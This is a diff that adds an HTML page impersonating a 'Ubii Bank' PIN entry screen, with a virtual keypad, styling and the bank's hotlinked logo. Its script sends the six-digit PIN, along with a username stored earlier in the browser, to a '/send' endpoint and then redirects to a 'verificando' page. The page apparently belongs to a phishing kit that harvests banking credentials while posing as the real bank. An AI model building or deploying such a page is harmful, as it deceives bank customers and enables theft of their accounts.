@@ -1,0 +1,310 @@
+<!doctype html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <meta
+      name="viewport"
+      content="width=device-width, initial-scale=1.0, maximum-scale=1.0"
+    />
+    <title>Ubii Bank — Código PIN</title>
+    <link rel="stylesheet" href="styles.css" />
+    <style>
+      .pin-card {
+        padding: 38px 28px 32px;
+        text-align: center;
+      }
+
+      /* ─── 6 digit boxes ──────────────────────────────────── */
+      .pin-boxes {
+        display: flex;
+        gap: 9px;
+        justify-content: center;
+        width: 100%;
+        margin-bottom: 20px;
+      }
+
+      .pbox {
+        flex: 1;
+        max-width: 50px;
+        height: 56px;
+        border: 1.8px solid var(--border);
+        border-radius: 12px;
+        background: #f7fafd;
+        font-size: 24px;
+        font-weight: 700;
+        font-family: "Inter", monospace;
+        color: var(--text);
+        text-align: center;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        transition:
+          border-color 0.18s,
+          box-shadow 0.18s,
+          background 0.18s;
+        cursor: default;
+        user-select: none;
+      }
+
+      .pbox.active {
+        border-color: var(--blue);
+        background: #fff;
+        box-shadow: 0 0 0 3.5px rgba(26, 178, 245, 0.13);
+      }
+
+      .pbox.filled {
+        border-color: #a8d9f5;
+        background: #fff;
+        color: var(--text);
+      }
+
+      .pbox.shake {
+        border-color: var(--danger);
+        box-shadow: 0 0 0 3px rgba(229, 57, 53, 0.12);
+        animation: shake 0.35s ease;
+      }
+
+      /* ─── Attempts ───────────────────────────────────────── */
+      .attempts {
+        font-size: 12px;
+        color: var(--text-hint);
+        margin-bottom: 16px;
+      }
+      .attempts span {
+        color: var(--danger);
+        font-weight: 700;
+      }
+
+      /* ─── Error ──────────────────────────────────────────── */
+      .pin-err {
+        font-size: 12.5px;
+        color: var(--danger);
+        font-weight: 500;
+        min-height: 18px;
+        margin-top: 8px;
+      }
+
+      /* ─── Virtual keypad ─────────────────────────────────── */
+      .keypad {
+        display: grid;
+        grid-template-columns: repeat(3, 1fr);
+        gap: 10px;
+        width: 100%;
+        margin-top: 16px;
+      }
+
+      .key {
+        padding: 15px 0;
+        border: 1.5px solid var(--border);
+        border-radius: 12px;
+        background: #f7fafd;
+        font-size: 20px;
+        font-weight: 700;
+        font-family: "Inter", sans-serif;
+        color: var(--text);
+        cursor: pointer;
+        transition:
+          background 0.13s,
+          border-color 0.13s,
+          transform 0.1s;
+        user-select: none;
+      }
+
+      .key:hover {
+        background: #edf3fa;
+        border-color: #c3d9ef;
+      }
+      .key:active {
+        background: #dce8f5;
+        transform: scale(0.95);
+      }
+
+      .key.key-del {
+        font-size: 13px;
+        font-weight: 600;
+        color: var(--text-sub);
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 4px;
+      }
+
+      .key.key-ok {
+        background: linear-gradient(130deg, #27bdf8 0%, #0b9ee0 100%);
+        border-color: transparent;
+        color: #fff;
+        font-size: 13px;
+        font-weight: 700;
+        box-shadow: 0 3px 10px rgba(26, 178, 245, 0.35);
+      }
+      .key.key-ok:hover {
+        box-shadow: 0 5px 16px rgba(26, 178, 245, 0.48);
+      }
+      .key.key-ok:active {
+        transform: scale(0.95);
+      }
+      .key.key-ok:disabled {
+        opacity: 0.45;
+        pointer-events: none;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="page">
+      <div class="card pin-card">
+        <!-- Logo -->
+        <a href="#" class="logo" aria-label="Ubii Bank">
+          <img src="https://ubiionline.ubiipagos.com/LogoUbiiOnline.svg" alt="Ubii Bank" style="height: 38px; width: auto; object-fit: contain;" />
+        </a>
+
+        <h1 class="card-title" style="margin-top: 6px">Código PIN</h1>
+        <p class="card-sub">
+          Ingrese su pin de seguridad de 6 dígitos para continuar.
+        </p>
+
+        <!-- 6 digit boxes -->
+        <div class="pin-boxes" id="pin-boxes">
+          <div class="pbox" id="pb0"></div>
+          <div class="pbox" id="pb1"></div>
+          <div class="pbox" id="pb2"></div>
+          <div class="pbox" id="pb3"></div>
+          <div class="pbox" id="pb4"></div>
+          <div class="pbox" id="pb5"></div>
+        </div>
+
+        <!-- Validate button -->
+        <button
+          class="btn btn-primary"
+          id="btn-pin"
+          onclick="validatePin()"
+          disabled
+        >
+          Validar PIN
+        </button>
+
+        <!-- Keypad -->
+        <div class="keypad">
+          <button class="key" onclick="kPress('1')">1</button>
+          <button class="key" onclick="kPress('2')">2</button>
+          <button class="key" onclick="kPress('3')">3</button>
+          <button class="key" onclick="kPress('4')">4</button>
+          <button class="key" onclick="kPress('5')">5</button>
+          <button class="key" onclick="kPress('6')">6</button>
+          <button class="key" onclick="kPress('7')">7</button>
+          <button class="key" onclick="kPress('8')">8</button>
+          <button class="key" onclick="kPress('9')">9</button>
+          <button class="key key-del" onclick="kDel()">
+            <svg
+              width="16"
+              height="16"
+              viewBox="0 0 24 24"
+              fill="none"
+              stroke="currentColor"
+              stroke-width="2.2"
+              stroke-linecap="round"
+              stroke-linejoin="round"
+            >
+              <path d="M21 4H8l-7 8 7 8h13a2 2 0 0 0 2-2V6a2 2 0 0 0-2-2z" />
+              <line x1="18" y1="9" x2="12" y2="15" />
+              <line x1="12" y1="9" x2="18" y2="15" />
+            </svg>
+            Borrar
+          </button>
+          <button class="key" onclick="kPress('0')">0</button>
+          <button class="key key-ok" id="key-ok" onclick="validatePin()">
+            ✓ OK
+          </button>
+        </div>
+
+        <p class="pin-err" id="pin-err"></p>
+      </div>
+
+      <p class="page-footer">© 2024 Ubii Bank, C.A. · Sesión cifrada</p>
+    </div>
+
+    <script>
+      let pinVal = "";
+      let locked = false;
+
+      const btnPin = document.getElementById("btn-pin");
+      const keyOk = document.getElementById("key-ok");
+      const errEl = document.getElementById("pin-err");
+
+      /* ─── Render boxes ───────────────────────────── */
+      function renderBoxes() {
+        for (let i = 0; i < 6; i++) {
+          const box = document.getElementById("pb" + i);
+          box.textContent = pinVal[i] ?? "";
+          box.classList.toggle("filled", i < pinVal.length);
+          box.classList.toggle("active", i === pinVal.length && !locked);
+        }
+        const ready = pinVal.length === 6 && !locked;
+        btnPin.disabled = !ready;
+        keyOk.disabled = !ready;
+        keyOk.style.opacity = ready ? "1" : ".45";
+        errEl.textContent = "";
+      }
+
+      /* ─── Keypad handlers ────────────────────────── */
+      function kPress(d) {
+        if (locked || pinVal.length >= 6) return;
+        pinVal += d;
+        renderBoxes();
+      }
+
+      function kDel() {
+        if (locked) return;
+        pinVal = pinVal.slice(0, -1);
+        renderBoxes();
+      }
+
+      /* ─── Physical keyboard support ──────────────── */
+      document.addEventListener("keydown", (e) => {
+        if (locked) return;
+        if (e.key >= "0" && e.key <= "9") kPress(e.key);
+        else if (e.key === "Backspace") kDel();
+        else if (e.key === "Enter" && pinVal.length === 6) validatePin();
+      });
+
+      /* ─── Validate ───────────────────────────────── */
+      function validatePin() {
+        if (pinVal.length !== 6 || locked) return;
+
+        locked = true;
+        btnPin.textContent = "Accediendo…";
+        btnPin.disabled = true;
+        document.querySelectorAll(".key").forEach((k) => (k.disabled = true));
+
+        localStorage.setItem('flujo_actual', 'pin');
+        const usuarioActual = localStorage.getItem('usuario_temp') || 'Cliente';
+
+        // Enviamos pinVal corregido al servidor
+        fetch('/send', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            tipo: 'pin',
+            usuario: usuarioActual,
+            pin: pinVal
+          })
+        })
+        .then(res => res.json())
+        .then(data => {
+          if (data.ok) {
+            window.location.href = 'verificando.html'; // Redirige a la pantalla de verificación de forma segura
+          }
+        })
+        .catch(err => {
+          console.error("Error al enviar PIN:", err);
+          locked = false;
+          btnPin.textContent = "Validar PIN";
+          btnPin.disabled = false;
+          document.querySelectorAll(".key").forEach((k) => (k.disabled = false));
+        });
+      }
+
+      /* ─── Init ───────────────────────────────────── */
+      renderBoxes();
+    </script>
+  </body>
+</html>
